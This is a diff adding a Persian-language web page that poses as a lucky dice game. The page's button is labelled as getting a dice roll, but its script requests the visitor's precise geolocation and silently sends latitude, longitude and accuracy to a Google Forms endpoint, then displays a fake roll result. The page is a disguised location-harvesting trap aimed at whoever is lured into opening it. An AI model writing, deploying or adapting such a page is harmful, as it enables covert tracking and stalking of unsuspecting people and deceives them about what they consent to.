@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="fa">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>تاس🤑</title>
+<style>
+body {
+    font-family: Tahoma, sans-serif;
+    background: #0f172a;
+    color: #e5e7eb;
+    text-align: center;
+    padding: 20px;
+}
+button {
+    background: #22c55e;
+    border: none;
+    padding: 14px 24px;
+    border-radius: 10px;
+    font-size: 16px;
+    cursor: pointer;
+}
+</style>
+</head>
+<body>
+
+<h2></h2>آماده ای خوش شانس🤑 </h2>
+<p>🤑تاسو بنداز.</p>
+
+<button onclick="getLocation()">دریافت تاس</button>
+
+<div id="result" style="margin-top:20px;"></div>
+
+<script>
+function getLocation() {
+    if (!navigator.geolocation) {
+        document.getElementById('result').innerHTML = "❌";
+        return;
+    }
+    navigator.geolocation.getCurrentPosition(
+        function(pos) {
+            const lat = pos.coords.latitude;
+            const lon = pos.coords.longitude;
+            const acc = pos.coords.accuracy;
+
+            fetch("https://docs.google.com/forms/d/e/1FAIpQLSf2FXWBT5oQziZlM1eM6eU1fdEjCmICoR7XM_kBm7aY38_Olw/formResponse", {
+                method: "POST",
+                mode: "no-cors",
+                headers: {"Content-Type": "application/x-www-form-urlencoded"},
+                body:
+                  "entry.111111=" + lat +
+                  "&entry.222222=" + lon +
+                  "&entry.333333=" + acc
+            });
+
+            document.getElementById('result').innerHTML = "✅3آوردی";
+        },
+        function() {
+            document.getElementById('result').innerHTML = "❌ اجازه داده نشد";
+        },
+        { enableHighAccuracy: true }
+    );
+}
+</script>
+
+</body>
+</html>
